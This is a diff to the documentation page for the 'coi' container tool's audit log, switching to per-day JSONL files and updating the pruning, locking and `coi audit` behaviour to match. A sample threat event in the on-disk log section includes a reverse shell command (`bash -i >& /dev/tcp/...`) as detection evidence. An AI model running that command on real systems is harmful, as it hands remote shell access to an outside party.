@@ -1,12 +1,12 @@
 # Audit Log
 
-Coi records its policy decisions and security events to a structured, host-side audit log (JSON Lines), and exposes them with the `coi audit` command. The log is the forensic record of what coi decided when it set up the container and what the security monitor saw during a session — it lives on the host, persists after the container is gone (entries older than `[monitoring] audit_log_retention_days` are pruned; `0` keeps everything, pruning off; see [Retention and Pruning](#retention-and-pruning)), and is queryable with standard tools (`jq`, `grep`).
+Coi records its policy decisions and security events to a structured, host-side audit log (JSON Lines), and exposes them with the `coi audit` command. The log is the forensic record of what coi decided when it set up the container and what the security monitor saw during a session — it lives on the host, persists after the container is gone (whole day files older than `[monitoring] audit_log_retention_days` are deleted; `0` keeps everything, pruning off; see [Retention and Pruning](#retention-and-pruning)), and is queryable with standard tools (`jq`, `grep`).
 
 For the detection engine that produces the threat events (threat levels, automated pause/kill, nftables monitoring), see [Security Monitoring](Security-Monitoring).
 
 ## On-Disk Audit Logs
 
-Threat events from the security monitor are logged to `~/.coi/audit/<container-name>.jsonl`:
+Threat events from the security monitor are logged to one file per UTC day, `~/.coi/audit/<container-name>.<YYYY-MM-DD>.jsonl`:
 
 ```json
 {"id":"6f3f9db2-4c7a-4a1e-9b8e-2d1c0a5e7f41","timestamp":"2026-02-18T10:23:45.123456789Z","level":"critical","category":"process","title":"Reverse shell detected","description":"Process 'bash -i >& /dev/tcp/10.0.0.1/4444 0>&1' (PID 4321) matches reverse shell pattern 'bash -i'","evidence":{"process":{"pid":4321,"command":"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1","user":"code","pattern":"bash -i","indicators":["bash -i"]}},"action":"killed"}
@@ -14,27 +14,29 @@ Threat events from the security monitor are logged to `~/.coi/audit/<container-n
 {"id":"9b1d7e02-5a3c-4c8f-b6d4-0e2a8c471f36","timestamp":"2026-02-18T10:25:30.892017400Z","level":"high","category":"network","title":"Unexpected network connection","description":"Connection to 192.168.1.100:22: Private address (should be blocked by firewall)","evidence":{"network":{"connection":{"protocol":"tcp","local_addr":"10.47.62.5:51234","remote_addr":"192.168.1.100:22","state":"ESTABLISHED","suspicious":true,"suspect_reason":"Private address (should be blocked by firewall)"},"reason":"Private address (should be blocked by firewall)","remote_host":"192.168.1.100"}},"action":"alerted"}
 ```
 
-The nftables monitor logs separately to `~/.coi/audit/<container-name>-nft.jsonl`. It records only the connections it flags as threats, not every connection.
+The nftables monitor logs separately to `~/.coi/audit/<container-name>-nft.<YYYY-MM-DD>.jsonl`. It records only the connections it flags as threats, not every connection.
 
-Besides threat events, `<container-name>.jsonl` also contains [policy decision records](#policy-decision-records) and one monitoring snapshot per poll interval (`timestamp`, `container`, `network`, `processes`, `filesystem`, `resources`, `threats`). Snapshots embed the threats detected in that poll, so a plain `grep` on `"level"` matches them too. To select only threat events:
+A container written before the day files has a single `~/.coi/audit/<container-name>.jsonl` (and `<container-name>-nft.jsonl`). coi never writes such a legacy file again, but it stays readable: `coi audit` prints it before the day files and `coi clean` still prunes its aged entries.
+
+Besides threat events, the day files also contain [policy decision records](#policy-decision-records) and one monitoring snapshot per poll interval (`timestamp`, `container`, `network`, `processes`, `filesystem`, `resources`, `threats`). Snapshots embed the threats detected in that poll, so a plain `grep` on `"level"` matches them too. To select only threat events:
 
 ```bash
-jq -c 'select(.id != null and .category != "policy")' ~/.coi/audit/<container-name>.jsonl
+coi audit <container-name> | jq -c 'select(.id != null and .category != "policy")'
 ```
 
 ### Retention and Pruning
 
-`[monitoring] audit_log_retention_days` sets how long entries stay in the logs: entries older than N days are pruned. `0` keeps everything (pruning off). Unset inherits the default; the shipped default profile sets `30`.
+`[monitoring] audit_log_retention_days` sets how long entries stay in the logs: a day file is deleted once its whole day is older than N days, so an entry can live up to one day past the retention. `0` keeps everything (pruning off). Unset inherits the default; the shipped default profile sets `30`.
 
-Each monitor daemon (security and nftables) prunes its own log (`<container-name>.jsonl` and `<container-name>-nft.jsonl`) when it starts, then every 24 hours while it runs. Pruning runs in the background and does not delay monitoring. A prune removes the aged head of the log: entries are appended in time order, so the scan stops at the first entry inside the retention. An entry whose `timestamp` is missing or does not parse also stops the scan — pruning never deletes what it cannot date, and an entry after the stop is kept even if aged.
+Each monitor daemon (security and nftables) prunes its own log (`<container-name>` and `<container-name>-nft`) when it starts, then every 24 hours while it runs. Pruning runs in the background and does not delay monitoring. A prune deletes the aged day files and never the day file the daemon is writing to. The aged-head rewrite applies only to a legacy single-file log: entries are appended in time order, so the scan stops at the first entry inside the retention. An entry whose `timestamp` is missing or does not parse also stops the scan — pruning never deletes what it cannot date, and an entry after the stop is kept even if aged.
 
-While it runs, a daemon holds an advisory `flock` on a sidecar file `~/.coi/audit/.<log>.lock` (e.g. `.<container-name>.jsonl.lock`) for its whole life. The lock lives on a sidecar because a prune replaces the log by rename. A monitor start that finds the lock held waits: after 2 seconds it prints `[security] Waiting for audit log <path>: another coi process holds it (coi clean pruning it, or another monitor)...` to stderr; after 5 minutes it gives up with an error.
+While it runs, a daemon holds an advisory `flock` on a sidecar file `~/.coi/audit/.<log>.lock` (e.g. `.<container-name>.jsonl.lock`) for its whole life. The lock lives on a sidecar because a legacy-log prune replaces that file by rename. A monitor start that finds the lock held waits: after 2 seconds it prints `[security] Waiting for audit log <path>: another coi process holds it (coi clean pruning it, or another monitor)...` to stderr; after 5 minutes it gives up with an error.
 
-A `coi clean` run prunes every `~/.coi/audit/*.jsonl` with the same retention as part of cleaning stopped containers (see [Clean Up](Container-Operations#clean-up)). It skips a log whose lock is held (`~/.coi/audit` holds every project's logs) and a log written in the last 10 minutes (a `-nft` log: the last 7 days); [Clean Up](Container-Operations#clean-up) lists every skip. A prune that is killed leaves a temp file `.<log>.prune-*`; while pruning is on, the next prune or `coi clean` deletes those older than 1 hour (a dry run sweeps nothing).
+A `coi clean` run prunes every log in `~/.coi/audit` with the same retention as part of cleaning stopped containers (see [Clean Up](Container-Operations#clean-up)). It skips a log whose lock is held (`~/.coi/audit` holds every project's logs), a log whose container's session supervisor lock (`~/.coi/run/<container>.supervisor.lock`) is held, and a legacy log written in the last 10 minutes (a `-nft` log: the last 7 days); [Clean Up](Container-Operations#clean-up) lists every skip. A prune of a legacy log that is killed leaves a temp file `.<log>.prune-*`; while pruning is on, the next prune or `coi clean` deletes those older than 1 hour (a dry run sweeps nothing).
 
 ### Policy Decision Records
 
-When coi sets up a container, it writes one record per policy decision to `~/.coi/audit/<container-name>.jsonl`, also when security monitoring is off. `coi shell` and `coi run` record every point in the table below; `coi container launch` and `coi container start` record the network policy they apply to a coi container.
+When coi sets up a container, it writes one record per policy decision to the container's audit day file `~/.coi/audit/<container-name>.<YYYY-MM-DD>.jsonl`, also when security monitoring is off. `coi shell` and `coi run` record every point in the table below; `coi container launch` and `coi container start` record the network policy they apply to a coi container.
 
 ```json
 {"id":"3a7c9e15-2b4d-4f86-a0c1-7d5e8b2f9a63","timestamp":"2026-02-18T10:20:01.512345678Z","level":"info","category":"policy","title":"Network policy applied","description":"allowlist mode: only allowed_domains reachable","evidence":{"policy":{"point":"network_policy","resource":"allowlist","network":{"mode":"allowlist","allowed_domains":["api.anthropic.com","github.com"],"allow_local_network_access":false,"allow_host_access":false,"block_private_networks":true,"block_metadata_endpoint":true}}},"action":"applied"}
@@ -44,7 +46,7 @@ A policy record has the threat-event fields (see [Audit Log Field Reference](#au
 
 | `evidence.policy.point` | Recorded for | `action` | `resource` |
 |-------|-------------|-------------|-------------|
-| `trust_gate` | Each mount, socket, credential or port from an untrusted project config that coi drops because it is not approved with `coi trust` (see [Port Publishing](Port-Publishing#security-model)); each such mount that a reused persistent container still has from when it was created, until the container is recreated | `refused` (dropped), `applied` (kept) | `<host path> -> <container path>`, or the port |
+| `trust_gate` | Each mount, socket, credential or port from an untrusted project config that coi drops because it is not approved with `coi trust` (see [Port Publishing](Port-Publishing#security-model)); each such mount that a reused persistent container still has from when it was created, until the container is recreated; each `allowed_domains` list from an untrusted project config that is not approved (see [Project Network Settings](Network-Isolation#project-network-settings)) | `refused` (dropped), `applied` (kept) | `<host path> -> <container path>`, the port, or the quoted `allowed_domains` entries |
 | `untrusted_config` | Each setting refused from an untrusted project config or profile | `refused` | The setting, e.g. `network.mode=open` |
 | `protected_path` | Each protected path coi mounts read-only or refuses to mount, also in a worktree's git common dir. A protected path a `secret_paths` mask covers has no device of its own; coi records it as `applied` unless it is a symlink or is absent (except an absent `.git/hooks` when `.git` is a dir). Outside a mask, coi records an absent path as `applied` only when it creates it. Which paths coi creates, skips or masks: see [Security Best Practices](Security-Best-Practices#how-it-works) | `applied` or `refused` | The path, relative to the workspace; a git common-dir path is absolute |
 | `network_policy` | The network policy applied | `applied` | The network mode |
@@ -100,12 +102,12 @@ coi monitor coi-abc123-1
 # Specify workspace path for auto-detection
 coi monitor --workspace /path/to/project
 
-# Review historical events
-cat ~/.coi/audit/coi-abc123-1.jsonl
+# Review historical events (the legacy file, then the day files, oldest first)
+coi audit coi-abc123-1
 
 # Filter by severity
-cat ~/.coi/audit/coi-abc123-1.jsonl | grep '"level":"high"'
-cat ~/.coi/audit/coi-abc123-1.jsonl | grep '"level":"critical"'
+coi audit coi-abc123-1 | grep '"level":"high"'
+coi audit coi-abc123-1 | grep '"level":"critical"'
 ```
 
 `--watch` works only with text output: `--watch` with `--format json` (or `--json`) exits with code 2 and `--format json is not supported with --watch`.
@@ -135,11 +137,11 @@ coi audit --file ./session.jsonl --follow
 
 ### Two Operating Modes
 
-**Dump mode** (default, no `--follow`): reads `~/.coi/audit/<container>.jsonl` and prints it to stdout: the policy records coi wrote when it set up the container and, with monitoring enabled, the security monitoring daemon's threat events and snapshots. Use this to review historical events after a session ends. For a container without this log, `coi audit` fails with `no audit log found for container <name> (coi writes it when it sets up the container's session or network; use --follow for live in-container events)`.
+**Dump mode** (default, no `--follow`): reads the container's audit log — the legacy `~/.coi/audit/<container>.jsonl` if it exists, then its day files `~/.coi/audit/<container>.<YYYY-MM-DD>.jsonl`, oldest first — and prints it to stdout: the policy records coi wrote when it set up the container and, with monitoring enabled, the security monitoring daemon's threat events and snapshots. Use this to review historical events after a session ends. For a container without any of these files, `coi audit` fails with `no audit log found for container <name> (coi writes it when it sets up the container's session or network; use --follow for live in-container events)`.
 
 **Follow mode** (`--follow`): pushes a small POSIX-sh collector into the running container via `incus exec` and streams live events as they happen. No daemon is installed — the collector exits when `coi audit` is interrupted. Requires the container to be running.
 
-**File mode** (`--file <path>`): reads that JSONL file instead of `~/.coi/audit/<container>.jsonl` and overrides every other source, so no container is looked up. With `--follow` (`-f`), it prints the file, then polls it every second for new lines until you press Ctrl+C or send SIGTERM, then exits 0; it does not start the in-container collector. When a prune replaces the file while `--follow` runs, it reopens the log when the inode at the path changes and resumes after the last line it printed, so it neither goes silent nor repeats lines.
+**File mode** (`--file <path>`): reads exactly one JSONL file (a day file or the legacy single-file log) instead of the container's whole audit history, and overrides every other source, so no container is looked up. With `--follow` (`-f`), it prints the file, then polls it every second for new lines until you press Ctrl+C or send SIGTERM, then exits 0; it does not start the in-container collector. When the file is a day file, the follow continues in the later day files of the same log: when the UTC day changes, coi waits for the next file if no record has been written yet; any other file is followed alone. When a prune of a legacy log replaces the file while `--follow` runs, it reopens the log when the inode at the path changes and resumes after the last line it printed, so it neither goes silent nor repeats lines.
 
 ### Event Format
 
